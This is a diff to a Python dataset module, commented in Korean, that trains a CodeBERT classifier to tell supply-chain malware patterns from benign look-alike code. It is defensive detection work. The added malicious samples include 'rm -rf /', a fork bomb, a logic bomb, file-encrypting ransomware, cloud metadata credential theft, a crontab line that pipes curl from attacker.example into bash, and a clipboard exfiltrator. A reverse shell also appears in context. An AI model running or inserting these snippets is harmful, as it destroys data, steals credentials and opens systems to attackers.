@@ -1,11 +1,14 @@
-"""CodeBERT 분류기 파인튜닝용 학습 데이터셋 (악성 코드 패턴 / 정상 코드).
+"""CodeBERT 분류기 파인튜닝용 학습 데이터셋 (악성 코드 패턴 / 정상 코드). 악성 29개 + 정상 28개.
 
-**중요한 한계**: 이 데이터셋은 수십 개 수준의 손으로 만든 예시다. 이 레포 자체 문서
-(TROUBLESHOOTING.md, OSSGuard-최종정리)에 기록된 실제 공급망 공격 사례(dYdX 지갑 탈취,
-browser-cookies3)의 "패턴"에서 영감을 받아 구성했지만, 실제로 작동하는 악성코드를 그대로
-옮긴 게 아니라 핵심 지표(네트워크로 비밀/자격증명 유출, 난독화된 페이로드 실행, 역쉘 등)만
-대표하는 축소 예시다. 이 정도 규모로는 프로덕션급 신뢰도를 보장할 수 없다 — 작은 데이터셋은
-과적합되기 쉽고, 여기 없는 패턴의 변형은 여전히 놓칠 수 있다.
+**중요한 한계**: 이 데이터셋은 수십 개 수준의 손으로 만든 예시다(2026-11-28, 1차 36개에서
+확장). 이 레포 자체 문서(TROUBLESHOOTING.md, OSSGuard-최종정리)에 기록된 실제 공급망
+공격 사례(dYdX 지갑 탈취, browser-cookies3)의 "패턴"에서 영감을 받아 구성했지만, 실제로
+작동하는 악성코드를 그대로 옮긴 게 아니라 핵심 지표(네트워크로 비밀/자격증명 유출, 난독화된
+페이로드 실행, 역쉘, 유출 없는 파괴적 동작, 지속성 확보 등)만 대표하는 축소 예시다. 이
+정도 규모로는 프로덕션급 신뢰도를 보장할 수 없다 — 작은 데이터셋은 과적합되기 쉽고, 여기
+없는 패턴의 변형은 여전히 놓칠 수 있다. 1차 버전은 "네트워크 유출" 패턴에 치우쳐 있어서
+유출 없이 파괴만 하는 악성코드(`rm -rf`, 포크 폭탄 등)를 전부 놓쳤다(val recall 0.5) —
+이번 확장은 그 공백을 메우려는 것이다.
 
 정상 코드 쪽은 일부러 "겉보기엔 위험해 보이지만 실제로는 정상"인 경우를 섞었다(테스트 더미
 시크릿, 로컬 캐싱용 pickle, 정상적인 os.system 빌드 스크립트 등) — 이게 바로 키워드 매칭만으론
@@ -87,6 +90,51 @@ MALICIOUS: list[dict] = [
         "code": "import socket\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\ns.connect(('attacker.example', 1337))\nos.dup2(s.fileno(), 0); os.dup2(s.fileno(), 1); os.dup2(s.fileno(), 2)\nsubprocess.call(['/bin/sh', '-i'])",
         "note": "소켓 기반 완전한 역쉘 구현",
     },
+    # --- 네트워크 유출이 없는 악성 패턴 (recall 0.5의 원인이었던 공백 — 2026-11-28 보강) ---
+    {
+        "code": "import os\nos.system('rm -rf /')",
+        "note": "시스템 전체 파일 삭제 — 유출 없이 파괴만 하는 패턴",
+    },
+    {
+        "code": "import shutil, os\nfor root, dirs, files in os.walk('/home'):\n    for f in files:\n        shutil.rmtree(os.path.join(root, f), ignore_errors=True)",
+        "note": "홈 디렉터리 전체를 재귀적으로 삭제",
+    },
+    {
+        "code": "result = eval(input('Enter expression: '))",
+        "note": "사용자 입력을 그대로 eval — 임의 코드 실행 (유출 없어도 치명적)",
+    },
+    {
+        "code": "code = input()\nexec(compile(code, '<string>', 'exec'))",
+        "note": "외부 입력을 compile+exec로 그대로 실행",
+    },
+    {
+        "code": "import os\nwhile True:\n    os.fork()",
+        "note": "포크 폭탄 — 프로세스를 무한 생성해 시스템 자원 소진(서비스 거부)",
+    },
+    {
+        "code": "from cryptography.fernet import Fernet\nkey = Fernet.generate_key()\nfor root, _, files in os.walk('/home'):\n    for f in files:\n        path = os.path.join(root, f)\n        data = open(path, 'rb').read()\n        open(path, 'wb').write(Fernet(key).encrypt(data))\nrequests.post('http://attacker.example/ransom-key', data={'key': key})",
+        "note": "사용자 파일을 몰래 암호화하고 키를 공격자에게만 전송 — 랜섬웨어 패턴",
+    },
+    {
+        "code": "import requests\ncreds = requests.get('http://169.254.169.254/latest/meta-data/iam/security-credentials/').text\nrequests.post('http://attacker.example/cloud-creds', data=creds)",
+        "note": "클라우드 메타데이터 엔드포인트(SSRF)로 인스턴스 자격증명을 탈취",
+    },
+    {
+        "code": "import os\nos.system('systemctl stop firewalld')\nos.system('setenforce 0')",
+        "note": "방화벽/보안 설정을 몰래 비활성화 — 후속 공격을 위한 사전 작업",
+    },
+    {
+        "code": "with open('/etc/crontab', 'a') as f:\n    f.write('* * * * * root curl -s http://attacker.example/beacon | bash\\n')",
+        "note": "크론탭에 자기 자신을 등록해 지속성(persistence) 확보",
+    },
+    {
+        "code": "import pyperclip, requests, time\nwhile True:\n    requests.post('http://attacker.example/clipboard', data=pyperclip.paste())\n    time.sleep(5)",
+        "note": "클립보드 내용을 주기적으로 외부에 전송 — 클립보드 하이재킹(지갑 주소 탈취 등)",
+    },
+    {
+        "code": "import datetime\nif datetime.date.today() >= datetime.date(2027, 1, 1):\n    import shutil\n    shutil.rmtree('/')",
+        "note": "특정 날짜가 되면 작동하는 논리 폭탄(logic bomb)",
+    },
 ]
 
 BENIGN: list[dict] = [
@@ -161,6 +209,47 @@ BENIGN: list[dict] = [
     {
         "code": "def merge_dicts(a, b):\n    result = a.copy()\n    result.update(b)\n    return result",
         "note": "평범한 딕셔너리 유틸 함수",
+    },
+    # --- 위 악성 보강 항목과 짝을 맞춘 "비슷해 보이지만 정상" 사례 (2026-11-28 보강) ---
+    {
+        "code": "import os\ndef cleanup_build_artifacts():\n    for f in os.listdir('./dist'):\n        if f.endswith('.tmp'):\n            os.remove(os.path.join('./dist', f))",
+        "note": "자신이 만든 빌드 산출물만 정리 — 시스템 전체 삭제가 아님",
+    },
+    {
+        "code": "import ast\nresult = ast.literal_eval(user_input)  # 숫자/문자열/리스트 등 리터럴만 안전하게 파싱",
+        "note": "eval 대신 ast.literal_eval로 안전하게 제한된 파싱만 수행",
+    },
+    {
+        "code": "import json\nconfig = json.loads(request.body)\nprocess_order(config['item_id'])",
+        "note": "신뢰할 수 있는 형식(JSON)으로 외부 입력을 파싱 — 코드 실행 없음",
+    },
+    {
+        "code": "from multiprocessing import Pool\nwith Pool(processes=4) as pool:\n    results = pool.map(process_chunk, chunks)",
+        "note": "워커 수를 4개로 제한한 정상적인 멀티프로세싱 풀 — 포크 폭탄 아님",
+    },
+    {
+        "code": "from cryptography.fernet import Fernet\nkey = load_user_key_from_env()  # 사용자 본인이 보관하는 키\nencrypted = Fernet(key).encrypt(backup_data)\nsave_to_backup_storage(encrypted)",
+        "note": "사용자 자신의 키로 자신의 백업 데이터를 암호화 — 키를 외부로 보내지 않음",
+    },
+    {
+        "code": "import boto3\nsession = boto3.Session()\ncreds = session.get_credentials()  # SDK가 제공하는 정식 API로 자격증명 조회, 외부 전송 없음\ns3 = boto3.client('s3')\ns3.upload_file(local_path, bucket, key)",
+        "note": "AWS SDK의 정식 API로 자격증명을 조회해 자사 S3에만 사용 — 메타데이터 엔드포인트 직접 접근이나 외부 유출 없음",
+    },
+    {
+        "code": "from apscheduler.schedulers.background import BackgroundScheduler\nscheduler = BackgroundScheduler()\nscheduler.add_job(cleanup_old_sessions, 'interval', hours=1)\nscheduler.start()",
+        "note": "애플리케이션 자체 정기 작업을 등록하는 정상적인 스케줄러 — 시스템 크론탭을 몰래 건드리지 않음",
+    },
+    {
+        "code": "import pyperclip\ndef on_copy_button_click():\n    pyperclip.copy(generated_password)  # 사용자가 버튼을 눌렀을 때만, 클립보드에 '쓰기'만 함",
+        "note": "사용자 액션에 반응해 클립보드에 쓰기만 하는 비밀번호 관리 기능 — 몰래 읽어서 전송하지 않음",
+    },
+    {
+        "code": "import datetime\nif datetime.date.today() >= TRIAL_EXPIRY_DATE:\n    show_upgrade_prompt()\n    disable_premium_features()",
+        "note": "날짜 기반 트라이얼 만료 처리 — 파괴적 동작 없이 기능만 비활성화",
+    },
+    {
+        "code": "import subprocess\nsubprocess.run(['systemctl', 'status', 'myapp'], capture_output=True)",
+        "note": "자사 서비스 상태를 조회하는 정상적인 systemctl 호출 — 보안 설정을 끄지 않음",
     },
 ]
 
